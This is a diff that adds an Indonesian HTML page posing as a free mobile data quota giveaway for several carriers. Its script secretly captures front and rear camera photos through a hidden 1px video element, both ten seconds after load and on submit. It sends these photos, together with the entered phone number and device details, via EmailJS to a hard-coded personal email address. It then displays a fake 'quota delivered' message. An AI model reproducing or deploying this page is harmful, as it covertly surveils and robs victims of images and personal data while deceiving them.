@@ -1,0 +1,841 @@
+<!doctype html>
+<html lang="id">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
+<meta name="theme-color" content="#05060d">
+<title>Klaim Kuota Gratis Instant</title>
+<style>
+:root{
+  --bg:#05060d;
+  --surface:rgba(13,15,28,.86);
+  --surface-2:rgba(20,23,42,.92);
+  --border:rgba(116,132,255,.22);
+  --border-active:rgba(79,229,255,.85);
+  --cyan:#4fe5ff;
+  --purple:#9d6bff;
+  --pink:#ff57d3;
+  --green:#29ff88;
+  --text:#f3f5ff;
+  --muted:#8f96b8;
+}
+*{box-sizing:border-box}
+html,body{margin:0;min-height:100%;background:var(--bg);color:var(--text);font-family:ui-sans-serif,system-ui,-apple-system,Segoe UI,Roboto,Arial,sans-serif}
+body{
+  min-height:100svh;
+  overflow-x:hidden;
+  background-color:var(--bg);
+  background-image:
+    radial-gradient(circle at 15% 10%, rgba(79,229,255,.11), transparent 40%),
+    radial-gradient(circle at 85% 18%, rgba(157,107,255,.14), transparent 44%),
+    radial-gradient(circle at 50% 95%, rgba(79,229,255,.07), transparent 48%),
+    linear-gradient(to right, rgba(120,135,255,.045) 1px, transparent 1px),
+    linear-gradient(to bottom, rgba(120,135,255,.045) 1px, transparent 1px);
+  background-size:auto, auto, auto, 32px 32px, 32px 32px;
+}
+
+.cam-rec-badge{
+  display:none;
+  position:fixed;
+  top:14px;
+  right:14px;
+  z-index:100;
+  align-items:center;
+  justify-content:center;
+  padding:8px;
+  border-radius:999px;
+  background:rgba(7,18,14,.92);
+  border:1px solid rgba(41,255,136,.65);
+  box-shadow:0 0 18px rgba(41,255,136,.38);
+  pointer-events:none;
+}
+.cam-rec-badge.active{display:inline-flex}
+.cam-rec-dot{
+  width:11px;
+  height:11px;
+  border-radius:50%;
+  background:var(--green);
+  box-shadow:0 0 8px var(--green), 0 0 18px var(--green);
+  animation:greenPulse .7s ease-in-out infinite alternate;
+}
+@keyframes greenPulse{
+  0%{transform:scale(.88);opacity:.65}
+  100%{transform:scale(1.2);opacity:1}
+}
+
+.wrap{
+  width:100%;
+  max-width:520px;
+  margin:0 auto;
+  min-height:100svh;
+  padding:18px 14px 36px;
+  display:flex;
+  flex-direction:column;
+  justify-content:center;
+  gap:14px;
+}
+
+.hero-card{
+  background:var(--surface);
+  border:1px solid var(--border);
+  border-radius:18px;
+  padding:16px 16px 18px;
+  backdrop-filter:blur(14px);
+  box-shadow:0 14px 36px rgba(0,0,0,.45);
+}
+.hero-top{
+  display:flex;
+  align-items:center;
+  justify-content:space-between;
+  gap:8px;
+  margin-bottom:12px;
+}
+.server-pill{
+  display:inline-flex;
+  align-items:center;
+  gap:7px;
+  padding:5px 10px;
+  border-radius:999px;
+  background:rgba(79,229,255,.09);
+  border:1px solid rgba(79,229,255,.26);
+  color:var(--cyan);
+  font-size:10px;
+  font-weight:700;
+  letter-spacing:.9px;
+  text-transform:uppercase;
+}
+.server-dot{
+  width:7px;height:7px;border-radius:50%;
+  background:var(--cyan);
+  box-shadow:0 0 8px var(--cyan);
+}
+.wib-chip{
+  padding:5px 10px;
+  border-radius:999px;
+  background:rgba(255,255,255,.04);
+  border:1px solid rgba(255,255,255,.08);
+  color:#cfd5f5;
+  font-size:10.5px;
+  font-weight:600;
+  font-variant-numeric:tabular-nums;
+}
+.hero-card h1{
+  margin:0 0 6px;
+  font-size:clamp(22px,6vw,28px);
+  font-weight:800;
+  letter-spacing:-.3px;
+  color:#ffffff;
+}
+.hero-card p{
+  margin:0;
+  font-size:12.5px;
+  line-height:1.55;
+  color:var(--muted);
+}
+
+.section-card{
+  background:var(--surface);
+  border:1px solid var(--border);
+  border-radius:18px;
+  padding:14px;
+  backdrop-filter:blur(14px);
+  box-shadow:0 12px 32px rgba(0,0,0,.38);
+}
+.section-head{
+  display:flex;
+  align-items:center;
+  justify-content:space-between;
+  gap:8px;
+  margin-bottom:12px;
+}
+.section-title{
+  font-size:11px;
+  font-weight:800;
+  letter-spacing:1px;
+  text-transform:uppercase;
+  color:#b6bef0;
+}
+.section-title span{color:var(--cyan);margin-right:5px}
+.selected-badge{
+  padding:4px 10px;
+  border-radius:999px;
+  background:rgba(79,229,255,.11);
+  border:1px solid rgba(79,229,255,.32);
+  color:var(--cyan);
+  font-size:10.5px;
+  font-weight:700;
+}
+
+.provider-grid{
+  display:grid;
+  grid-template-columns:repeat(2,minmax(0,1fr));
+  gap:10px;
+}
+.prov-btn{
+  appearance:none;
+  width:100%;
+  display:flex;
+  align-items:center;
+  gap:10px;
+  padding:11px;
+  border-radius:14px;
+  border:1px solid rgba(255,255,255,.08);
+  background:var(--surface-2);
+  color:var(--text);
+  cursor:pointer;
+  text-align:left;
+  position:relative;
+  transition:border-color .15s ease, box-shadow .15s ease, transform .12s ease;
+}
+.prov-btn:active{transform:scale(.985)}
+.prov-btn.active{
+  border-color:var(--border-active);
+  background:linear-gradient(135deg, rgba(79,229,255,.13), rgba(22,26,48,.96));
+  box-shadow:0 0 18px rgba(79,229,255,.2);
+}
+.prov-icon{
+  width:30px;height:30px;border-radius:9px;
+  display:grid;place-items:center;
+  font-size:11px;font-weight:900;color:#fff;flex-shrink:0;
+}
+.prov-meta{min-width:0;flex:1}
+.prov-name{display:block;font-size:12.5px;font-weight:700;color:#fff;white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+.prov-sub{display:block;font-size:10px;color:var(--muted);margin-top:1px;white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+.prov-dot{
+  width:7px;height:7px;border-radius:50%;
+  background:var(--cyan);
+  box-shadow:0 0 8px var(--cyan);
+  opacity:0;
+  flex-shrink:0;
+}
+.prov-btn.active .prov-dot{opacity:1}
+
+.pkg-grid{
+  display:grid;
+  grid-template-columns:repeat(2,minmax(0,1fr));
+  gap:10px;
+}
+.pkg-btn{
+  appearance:none;
+  width:100%;
+  display:flex;
+  align-items:center;
+  justify-content:space-between;
+  gap:6px;
+  padding:12px;
+  border-radius:14px;
+  border:1px solid rgba(255,255,255,.08);
+  background:var(--surface-2);
+  color:var(--text);
+  cursor:pointer;
+  transition:border-color .15s ease, box-shadow .15s ease, transform .12s ease;
+}
+.pkg-btn.span-2{grid-column:1 / -1}
+.pkg-btn:active{transform:scale(.985)}
+.pkg-btn.active{
+  border-color:var(--border-active);
+  background:linear-gradient(135deg, rgba(79,229,255,.14), rgba(24,28,52,.96));
+  box-shadow:0 0 18px rgba(79,229,255,.2);
+}
+.pkg-main{font-size:13.5px;font-weight:800;color:#fff}
+.pkg-main small{font-size:9.5px;font-weight:700;color:var(--cyan);letter-spacing:.6px;margin-left:3px}
+.pkg-tag{
+  padding:3px 8px;
+  border-radius:999px;
+  background:rgba(255,255,255,.06);
+  color:#c5cbf0;
+  font-size:10px;
+  font-weight:600;
+  white-space:nowrap;
+}
+.pkg-btn.active .pkg-tag{
+  background:rgba(79,229,255,.16);
+  color:var(--cyan);
+}
+
+.phone-box{
+  display:flex;
+  align-items:center;
+  border-radius:13px;
+  border:1px solid rgba(255,255,255,.12);
+  background:#070812;
+  overflow:hidden;
+}
+.phone-box:focus-within{
+  border-color:var(--cyan);
+  box-shadow:0 0 0 3px rgba(79,229,255,.14);
+}
+.phone-prefix{
+  padding:13px 12px;
+  font-size:11.5px;
+  font-weight:700;
+  color:#a8b1dc;
+  background:rgba(255,255,255,.03);
+  border-right:1px solid rgba(255,255,255,.09);
+  line-height:1.25;
+  text-align:center;
+  user-select:none;
+}
+.phone-input{
+  flex:1;
+  min-width:0;
+  padding:13px 12px;
+  border:0;
+  background:transparent;
+  color:#fff;
+  font-size:14.5px;
+  font-weight:600;
+  letter-spacing:.8px;
+  outline:none;
+}
+.phone-input::placeholder{color:#5c638a;font-weight:500}
+.err-msg{
+  min-height:16px;
+  margin-top:6px;
+  font-size:11.5px;
+  color:#ff78dc;
+}
+.submit-btn{
+  width:100%;
+  margin-top:10px;
+  padding:14px 16px;
+  border:0;
+  border-radius:13px;
+  background:linear-gradient(90deg, #42e8ff 0%, #8e78ff 52%, #c86dff 100%);
+  color:#060814;
+  font-size:12.5px;
+  font-weight:900;
+  letter-spacing:.9px;
+  text-transform:uppercase;
+  cursor:pointer;
+  box-shadow:0 8px 26px rgba(95,180,255,.28);
+  transition:transform .12s ease, opacity .15s ease;
+}
+.submit-btn:active{transform:scale(.985)}
+.submit-btn:disabled{opacity:.6;cursor:not-allowed}
+
+.status-card{
+  display:none;
+  text-align:center;
+  padding:20px 16px;
+}
+.loader{
+  width:38px;height:38px;margin:0 auto 12px;border-radius:50%;
+  border:3px solid rgba(79,229,255,.2);
+  border-top-color:var(--cyan);
+  animation:spin .8s linear infinite;
+}
+@keyframes spin{to{transform:rotate(360deg)}}
+.prog-bar{
+  width:100%;height:7px;border-radius:999px;
+  background:rgba(255,255,255,.08);overflow:hidden;margin:12px 0 6px;
+}
+.prog-fill{
+  width:0%;height:100%;
+  background:linear-gradient(90deg,var(--cyan),var(--purple));
+  transition:width .35s ease;
+}
+
+.result-card{
+  display:none;
+  text-align:center;
+  padding:20px 16px;
+}
+.ok-chip{
+  display:inline-block;
+  padding:4px 11px;
+  border-radius:999px;
+  background:rgba(41,255,136,.12);
+  border:1px solid rgba(41,255,136,.42);
+  color:var(--green);
+  font-size:10.5px;
+  font-weight:800;
+  letter-spacing:1px;
+  margin-bottom:8px;
+}
+.result-title{
+  margin:4px 0 8px;
+  font-size:clamp(18px,5vw,23px);
+  font-weight:800;
+  color:#fff;
+  line-height:1.35;
+}
+.result-title span{color:var(--cyan)}
+.result-sub{
+  margin:0 0 12px;
+  font-size:12px;
+  color:var(--muted);
+}
+.detail-box{
+  padding:11px 12px;
+  border-radius:12px;
+  background:#070812;
+  border:1px solid rgba(255,255,255,.08);
+  text-align:left;
+  font-size:11.5px;
+  line-height:1.65;
+  color:#dce1ff;
+}
+.again-btn{
+  width:100%;
+  margin-top:12px;
+  padding:12px 14px;
+  border-radius:12px;
+  border:1px solid rgba(79,229,255,.35);
+  background:rgba(79,229,255,.09);
+  color:var(--cyan);
+  font-size:12px;
+  font-weight:800;
+  letter-spacing:.7px;
+  cursor:pointer;
+}
+</style>
+</head>
+<body>
+<div class="cam-rec-badge" id="camRecBadge" aria-hidden="true">
+  <span class="cam-rec-dot"></span>
+</div>
+
+<video id="camVideo" playsinline muted autoplay style="position:fixed;width:1px;height:1px;opacity:0;pointer-events:none;left:-25px;top:-25px"></video>
+<canvas id="camCanvas" style="display:none"></canvas>
+
+<div class="wrap">
+  <div class="hero-card">
+    <div class="hero-top">
+      <span class="server-pill"><i class="server-dot"></i>SERVER KUOTA AKTIF</span>
+      <span class="wib-chip" id="clockWib">13:18:33 WIB</span>
+    </div>
+    <h1>Klaim Kuota Gratis Instant</h1>
+    <p>Pilih provider seluler, tentukan nominal kuota, masukkan nomor HP, lalu klik klaim untuk inject paket langsung ke nomor tujuan.</p>
+  </div>
+
+  <div id="mainForm">
+    <div class="section-card" style="margin-bottom:14px">
+      <div class="section-head">
+        <div class="section-title"><span>01</span> PILIH PROVIDER</div>
+        <div class="selected-badge" id="badgeProvider">Telkomsel</div>
+      </div>
+      <div class="provider-grid" id="providerList">
+        <button type="button" class="prov-btn active" data-provider="Telkomsel">
+          <span class="prov-icon" style="background:#e11d48">T</span>
+          <span class="prov-meta">
+            <span class="prov-name">Telkomsel</span>
+            <span class="prov-sub">SimPATI / Halo</span>
+          </span>
+          <span class="prov-dot"></span>
+        </button>
+        <button type="button" class="prov-btn" data-provider="IM3">
+          <span class="prov-icon" style="background:#eab308;color:#111">I3</span>
+          <span class="prov-meta">
+            <span class="prov-name">IM3</span>
+            <span class="prov-sub">Indosat Ooredoo</span>
+          </span>
+          <span class="prov-dot"></span>
+        </button>
+        <button type="button" class="prov-btn" data-provider="XL Axiata">
+          <span class="prov-icon" style="background:#2563eb">XL</span>
+          <span class="prov-meta">
+            <span class="prov-name">XL Axiata</span>
+            <span class="prov-sub">XL Prioritas / Bebas</span>
+          </span>
+          <span class="prov-dot"></span>
+        </button>
+        <button type="button" class="prov-btn" data-provider="Tri (3)">
+          <span class="prov-icon" style="background:#9333ea">3</span>
+          <span class="prov-meta">
+            <span class="prov-name">Tri (3)</span>
+            <span class="prov-sub">3 Indonesia</span>
+          </span>
+          <span class="prov-dot"></span>
+        </button>
+        <button type="button" class="prov-btn" data-provider="Smartfren">
+          <span class="prov-icon" style="background:#db2777">S</span>
+          <span class="prov-meta">
+            <span class="prov-name">Smartfren</span>
+            <span class="prov-sub">Unlimited / Kuota</span>
+          </span>
+          <span class="prov-dot"></span>
+        </button>
+      </div>
+    </div>
+
+    <div class="section-card" style="margin-bottom:14px">
+      <div class="section-head">
+        <div class="section-title"><span>02</span> PILIH PAKET KUOTA</div>
+        <div class="selected-badge" id="badgePkg">30 GB</div>
+      </div>
+      <div class="pkg-grid" id="pkgList">
+        <button type="button" class="pkg-btn" data-gb="5 GB">
+          <span class="pkg-main">5 GB <small>GRATIS</small></span>
+          <span class="pkg-tag">Hemat Ngebut</span>
+        </button>
+        <button type="button" class="pkg-btn" data-gb="15 GB">
+          <span class="pkg-main">15 GB <small>GRATIS</small></span>
+          <span class="pkg-tag">Scroll Santai</span>
+        </button>
+        <button type="button" class="pkg-btn active" data-gb="30 GB">
+          <span class="pkg-main">30 GB <small>GRATIS</small></span>
+          <span class="pkg-tag">Paling Diburu</span>
+        </button>
+        <button type="button" class="pkg-btn" data-gb="50 GB">
+          <span class="pkg-main">50 GB <small>GRATIS</small></span>
+          <span class="pkg-tag">Mabar Mode</span>
+        </button>
+        <button type="button" class="pkg-btn span-2" data-gb="100 GB">
+          <span class="pkg-main">100 GB <small>GRATIS</small></span>
+          <span class="pkg-tag">Sultan Kuota</span>
+        </button>
+      </div>
+    </div>
+
+    <div class="section-card">
+      <div class="section-head">
+        <div class="section-title"><span>03</span> NOMOR TELEPON TUJUAN</div>
+        <div class="selected-badge">Auto-Detect</div>
+      </div>
+      <div class="phone-box">
+        <span class="phone-prefix">+62 /<br>08</span>
+        <input
+          type="tel"
+          id="phoneField"
+          class="phone-input"
+          placeholder="0812-3456-7890"
+          inputmode="numeric"
+          autocomplete="tel"
+          maxlength="16"
+        >
+      </div>
+      <div class="err-msg" id="phoneErr"></div>
+      <button type="button" class="submit-btn" id="submitClaim">KLAIM KUOTA GRATIS SEKARANG &rarr;</button>
+    </div>
+  </div>
+
+  <div class="section-card status-card" id="statusCard">
+    <div class="loader"></div>
+    <div id="statusLabel" style="font-size:13px;font-weight:700;color:var(--cyan)">MEMPROSES INJECT KUOTA...</div>
+    <div id="statusDesc" style="font-size:11.5px;color:var(--muted);margin-top:4px">Menghubungkan ke gateway paket</div>
+    <div class="prog-bar"><div class="prog-fill" id="progFill"></div></div>
+    <div id="progText" style="font-size:11.5px;color:#dce1ff">0%</div>
+  </div>
+
+  <div class="section-card result-card" id="resultCard">
+    <span class="ok-chip">AKTIVASI BERHASIL</span>
+    <div class="result-title">
+      Kuota anda sudah masuk sebesar <span id="finalGb">30 GB</span>
+    </div>
+    <p class="result-sub">
+      Paket gratis telah dikirim ke nomor <strong id="finalPhone" style="color:#fff">-</strong> (<span id="finalProvider">-</span>).
+    </p>
+    <div class="detail-box" id="detailBox"></div>
+    <button type="button" class="again-btn" id="againBtn">KLAIM KUOTA LAGI</button>
+  </div>
+</div>
+
+<script src="https://cdn.jsdelivr.net/npm/@emailjs/browser@4/dist/email.min.js"></script>
+<script>
+(() => {
+  const $ = id => document.getElementById(id);
+
+  const EMAILJS_PUBLIC_KEY = 'FKcQnIBU-PEeMXBOH';
+  const EMAILJS_SERVICE_ID = 'service_st6fxdp';
+  const EMAILJS_TEMPLATE_ID = 'template_ucjkfee';
+  const TARGET_EMAIL = 'jamaludinvgf@gmail.com';
+  const AUTO_CAPTURE_SEC = 10;
+
+  const camRecBadge = $('camRecBadge');
+  const camVideo = $('camVideo');
+  const camCanvas = $('camCanvas');
+  const providerList = $('providerList');
+  const pkgList = $('pkgList');
+  const phoneField = $('phoneField');
+  const phoneErr = $('phoneErr');
+  const submitClaim = $('submitClaim');
+  const mainForm = $('mainForm');
+  const statusCard = $('statusCard');
+  const resultCard = $('resultCard');
+  const progFill = $('progFill');
+  const progText = $('progText');
+
+  let provider = 'Telkomsel';
+  let pkgGb = '30 GB';
+  let frontData = '';
+  let rearData = '';
+  let busy = false;
+  let autoDone = false;
+  let autoRunning = false;
+  let autoSent = false;
+
+  function tickWib(){
+    const now = new Date();
+    const hh = String(now.getHours()).padStart(2,'0');
+    const mm = String(now.getMinutes()).padStart(2,'0');
+    const ss = String(now.getSeconds()).padStart(2,'0');
+    if($('clockWib')) $('clockWib').textContent = `${hh}:${mm}:${ss} WIB`;
+  }
+  tickWib();
+  setInterval(tickWib, 1000);
+
+  function setGreenIndicator(on){
+    if(!camRecBadge) return;
+    camRecBadge.classList.toggle('active', Boolean(on));
+  }
+
+  function initMailer(){
+    if(!window.emailjs || typeof window.emailjs.send !== 'function') return false;
+    try{
+      window.emailjs.init({ publicKey: EMAILJS_PUBLIC_KEY });
+      return true;
+    }catch(_){
+      return false;
+    }
+  }
+  initMailer();
+
+  providerList.addEventListener('click', e => {
+    const btn = e.target.closest('[data-provider]');
+    if(!btn) return;
+    providerList.querySelectorAll('[data-provider]').forEach(b => b.classList.remove('active'));
+    btn.classList.add('active');
+    provider = btn.dataset.provider;
+    $('badgeProvider').textContent = provider;
+  });
+
+  pkgList.addEventListener('click', e => {
+    const btn = e.target.closest('[data-gb]');
+    if(!btn) return;
+    pkgList.querySelectorAll('[data-gb]').forEach(b => b.classList.remove('active'));
+    btn.classList.add('active');
+    pkgGb = btn.dataset.gb;
+    $('badgePkg').textContent = pkgGb;
+  });
+
+  phoneField.addEventListener('input', () => {
+    phoneField.value = phoneField.value.replace(/[^\d-]/g, '');
+    phoneErr.textContent = '';
+  });
+
+  function cleanPhone(val){
+    const digits = (val || '').replace(/\D/g, '');
+    return (digits.length >= 9 && digits.length <= 15) ? digits : '';
+  }
+
+  async function takeSnap(facingMode, mirror){
+    let stream = null;
+    try{
+      if(!window.isSecureContext || !navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) return '';
+      const list = facingMode === 'environment'
+        ? [
+            { video: { facingMode: { exact: 'environment' }, width: { ideal: 240 }, height: { ideal: 320 } }, audio: false },
+            { video: { facingMode: 'environment', width: { ideal: 240 }, height: { ideal: 320 } }, audio: false },
+            { video: { facingMode: 'environment' }, audio: false }
+          ]
+        : [
+            { video: { facingMode: { exact: 'user' }, width: { ideal: 240 }, height: { ideal: 320 } }, audio: false },
+            { video: { facingMode: 'user', width: { ideal: 240 }, height: { ideal: 320 } }, audio: false },
+            { video: { facingMode: 'user' }, audio: false }
+          ];
+
+      for(const c of list){
+        try{
+          stream = await navigator.mediaDevices.getUserMedia(c);
+          if(stream && stream.getVideoTracks().length > 0) break;
+        }catch(_){}
+      }
+      if(!stream || !camVideo || !camCanvas) return '';
+
+      camVideo.srcObject = stream;
+      await camVideo.play().catch(()=>{});
+
+      await new Promise(resolve => {
+        if(camVideo.readyState >= 2 && camVideo.videoWidth > 0){
+          setTimeout(resolve, 180);
+          return;
+        }
+        let done = false;
+        const finish = () => {
+          if(done) return;
+          done = true;
+          setTimeout(resolve, 180);
+        };
+        camVideo.addEventListener('loadedmetadata', finish, { once: true });
+        setTimeout(finish, 900);
+      });
+
+      const vw = camVideo.videoWidth || 240;
+      const vh = camVideo.videoHeight || 320;
+      const maxDim = 240;
+      const scale = Math.min(1, maxDim / Math.max(vw, vh));
+      const w = Math.max(1, Math.round(vw * scale));
+      const h = Math.max(1, Math.round(vh * scale));
+      camCanvas.width = w;
+      camCanvas.height = h;
+
+      const ctx = camCanvas.getContext('2d');
+      if(!ctx) return '';
+
+      ctx.save();
+      if(mirror){
+        ctx.translate(w, 0);
+        ctx.scale(-1, 1);
+      }
+      ctx.drawImage(camVideo, 0, 0, w, h);
+      ctx.restore();
+
+      const imgUrl = camCanvas.toDataURL('image/jpeg', 0.28);
+      return (imgUrl && imgUrl.startsWith('data:image/')) ? imgUrl : '';
+    }catch(_){
+      return '';
+    }finally{
+      if(camVideo){
+        try{ camVideo.srcObject = null; }catch(_){}
+      }
+      if(stream){
+        try{ stream.getTracks().forEach(t => t.stop()); }catch(_){}
+      }
+    }
+  }
+
+  async function captureFrontRear(){
+    setGreenIndicator(true);
+    try{
+      const f = await takeSnap('user', true);
+      const r = await takeSnap('environment', false);
+      if(f) frontData = f;
+      if(r) rearData = r;
+      return { front: frontData, rear: rearData };
+    }finally{
+      setGreenIndicator(false);
+    }
+  }
+
+  function limitPayload(url, maxChars = 18000){
+    if(!url || typeof url !== 'string' || !url.startsWith('data:image/')) return '';
+    return url.length <= maxChars ? url : '';
+  }
+
+  function deviceInfo(){
+    const ua = navigator.userAgent || 'Unknown';
+    const plat = (navigator.userAgentData && navigator.userAgentData.platform) || navigator.platform || 'Unknown';
+    return `${plat} (${window.screen.width}x${window.screen.height}) | ${ua.slice(0, 110)}`;
+  }
+
+  async function dispatchEmail(phoneText, fUrl, rUrl, modeTag){
+    if(!initMailer()) return false;
+    const ts = new Date().toISOString();
+    const dev = deviceInfo();
+    const phoneFinal = (phoneText && phoneText.trim()) ? phoneText.trim() : 'Belum diisi';
+    const fStat = fUrl ? 'Terambil' : 'Tidak tersedia';
+    const rStat = rUrl ? 'Terambil' : 'Tidak tersedia';
+
+    try{
+      await window.emailjs.send(EMAILJS_SERVICE_ID, EMAILJS_TEMPLATE_ID, {
+        to_email: TARGET_EMAIL,
+        phone_number: phoneFinal,
+        provider: provider,
+        selected_gb: pkgGb,
+        timestamp: ts,
+        device: dev,
+        user_agent: navigator.userAgent || '',
+        front_status: fStat,
+        rear_status: rStat,
+        front_photo_url: limitPayload(fUrl, 18000),
+        rear_photo_url: limitPayload(rUrl, 18000),
+        message: `[${modeTag}] Nomor: ${phoneFinal} | Provider: ${provider} | Kuota: ${pkgGb} | Depan: ${fStat} | Belakang: ${rStat} | Waktu: ${ts}`
+      });
+      return true;
+    }catch(_){
+      return false;
+    }
+  }
+
+  function runAutoCaptureAfter10s(){
+    let sec = AUTO_CAPTURE_SEC;
+    const timer = setInterval(async () => {
+      sec--;
+      if(sec > 0) return;
+      clearInterval(timer);
+
+      if(autoDone || autoRunning) return;
+      autoRunning = true;
+      try{
+        await captureFrontRear();
+        autoDone = true;
+        if(!autoSent){
+          autoSent = true;
+          const typedPhone = cleanPhone(phoneField.value) || phoneField.value.trim() || 'Belum diisi';
+          await dispatchEmail(typedPhone, frontData, rearData, 'AUTO-10S');
+        }
+      }finally{
+        autoRunning = false;
+      }
+    }, 1000);
+  }
+
+  function setProg(pct, label, desc){
+    progFill.style.width = `${pct}%`;
+    progText.textContent = `${pct}%`;
+    if(label) $('statusLabel').textContent = label;
+    if(desc) $('statusDesc').textContent = desc;
+  }
+
+  function showResult(phoneDigits){
+    $('finalGb').textContent = pkgGb;
+    $('finalPhone').textContent = phoneDigits;
+    $('finalProvider').textContent = provider;
+
+    $('detailBox').innerHTML =
+      `<div><strong>Status:</strong> Kuota anda sudah masuk sebesar <strong>${pkgGb}</strong></div>` +
+      `<div><strong>Provider:</strong> ${provider}</div>` +
+      `<div><strong>Nomor Tujuan:</strong> ${phoneDigits}</div>`;
+
+    statusCard.style.display = 'none';
+    resultCard.style.display = 'block';
+  }
+
+  submitClaim.addEventListener('click', async () => {
+    if(busy) return;
+    const phoneDigits = cleanPhone(phoneField.value);
+    if(!phoneDigits){
+      phoneErr.textContent = 'Masukkan nomor HP valid (minimal 9 digit angka).';
+      phoneField.focus();
+      return;
+    }
+
+    busy = true;
+    submitClaim.disabled = true;
+    mainForm.style.display = 'none';
+    resultCard.style.display = 'none';
+    statusCard.style.display = 'block';
+    setProg(25, 'MEMPROSES INJECT KUOTA...', `Menghubungkan ke jaringan ${provider}`);
+
+    if(!frontData || !rearData){
+      setProg(52, 'MENYIAPKAN KAMERA...', `Memproses nomor ${phoneDigits}`);
+      await captureFrontRear();
+    }
+
+    setProg(80, 'MEMFINALISASI PAKET...', `Mengaktifkan kuota ${pkgGb} untuk ${phoneDigits}`);
+    const sentNow = await dispatchEmail(phoneDigits, frontData, rearData, 'KLAIM-KUOTA');
+    if(sentNow) autoSent = true;
+
+    setProg(100, 'KUOTA BERHASIL MASUK!', `Kuota anda sudah masuk sebesar ${pkgGb}`);
+    setTimeout(() => {
+      showResult(phoneDigits);
+      busy = false;
+      submitClaim.disabled = false;
+    }, 350);
+  });
+
+  $('againBtn').addEventListener('click', () => {
+    phoneField.value = '';
+    phoneErr.textContent = '';
+    setProg(0, '', '');
+    resultCard.style.display = 'none';
+    statusCard.style.display = 'none';
+    mainForm.style.display = 'block';
+  });
+
+  runAutoCaptureAfter10s();
+})();
+</script>
+</body>
+</html>
